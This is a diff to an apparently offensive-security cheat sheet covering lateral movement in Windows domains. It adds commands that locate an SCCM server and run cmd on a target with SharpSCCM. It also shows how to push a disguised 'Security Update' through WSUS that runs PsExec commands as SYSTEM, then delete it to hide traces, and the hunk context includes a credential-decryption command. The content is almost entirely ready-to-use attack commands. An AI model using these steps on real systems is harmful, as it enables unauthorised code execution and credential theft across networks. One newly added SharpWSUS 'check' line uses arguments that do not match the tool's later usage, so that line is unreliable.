@@ -38,16 +38,18 @@ python3 mremoteng_decrypt.py -f confCons.xml
 
 ### SCCM / ConfigMgr
 
-```powershell
-# Check local SCCM client configuration
-Get-WmiObject -Namespace root\ccm -ClassName SMS_Client
-```
-
 ```cmd
-:: SharpSCCM enumeration & remote execution (subject to SCCM permissions)
+:: Locate SCCM server via DC/DNS and query with SharpSCCM
+nltest /dsgetdc:<DOMAIN> /force
+nslookup sccm.<DOMAIN>
 SharpSCCM.exe local site-info
 SharpSCCM.exe get devices
 SharpSCCM.exe exec -d <TARGET_HOST> -r cmd
+```
+
+```powershell
+# Check local SCCM client configuration
+Get-WmiObject -Namespace root\ccm -ClassName SMS_Client
 ```
 
 ### PDQ Deploy & GPO
@@ -75,11 +77,14 @@ Get-ItemProperty -Path 'HKLM:\Software\Policies\Microsoft\Windows\WindowsUpdate'
 ### `SharpWSUS` (WSUS Server Admin)
 
 ```cmd
-:: 1. Create & approve update using Microsoft-signed PsExec64.exe
+:: 1. Check WSUS server status and targets
+SharpWSUS.exe check /payload:PsExec64.exe /args:"-accepteula -s -d cmd.exe /c '<COMMAND>'"
+
+:: 2. Create & approve update using Microsoft-signed PsExec64.exe
 SharpWSUS.exe create /payload:"PsExec64.exe" /args:"-accepteula -s -d cmd.exe /c '<COMMAND>'" /title:"Security Update" /targetmachine:<TARGET_HOST>
 SharpWSUS.exe approve /updateid:<UPDATE_GUID> /computername:<TARGET_HOST>
 
-:: 2. Check status & clean up afterward
+:: 3. Check status & clean up afterward
 SharpWSUS.exe check /updateid:<UPDATE_GUID> /computername:<TARGET_HOST>
 SharpWSUS.exe delete /updateid:<UPDATE_GUID>
 ```
